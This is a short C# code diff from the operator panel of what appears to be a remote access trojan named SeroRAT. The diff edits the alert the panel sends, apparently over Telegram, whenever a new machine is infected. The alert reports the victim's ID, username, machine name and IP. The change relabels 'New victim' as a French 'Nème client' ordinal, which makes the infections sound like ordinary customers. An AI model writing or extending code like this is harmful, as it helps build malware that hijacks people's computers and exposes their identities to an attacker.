@@ -500,8 +500,9 @@ public partial class ServerWindow : ThemedWindow
             var paris   = TimeZoneInfo.ConvertTimeFromUtc(DateTime.UtcNow, parisTz)
                               .ToString("yyyy-MM-dd HH:mm") + " (Paris)";
 
+            var clientLabel = TgFrenchOrdinal(count);
             var msg =
-                $"New victim {TgOrdinal(count)} - SeroRAT\n\n" +
+                $"{clientLabel} - SeroRAT\n\n" +
                 $"ID: {c.Id}\n" +
                 $"User: {c.Username}@{c.MachineName}\n" +
                 $"IP: {c.IP}\n" +
@@ -539,6 +540,24 @@ public partial class ServerWindow : ThemedWindow
             _ => (n % 10) switch { 1 => "st", 2 => "nd", 3 => "rd", _ => "th" }
         };
         return $"{n}{suffix}";
+    }
+
+    private static string TgFrenchOrdinal(int n)
+    {
+        return n switch
+        {
+            1 => "1er client",
+            2 => "2ème client",
+            3 => "3ème client",
+            4 => "4ème client",
+            5 => "5ème client",
+            6 => "6ème client",
+            7 => "7ème client",
+            8 => "8ème client",
+            9 => "9ème client",
+            10 => "10ème client",
+            _ => $"{n}ème client"
+        };
     }
 
     // ── Server Control ──────────────────────────────
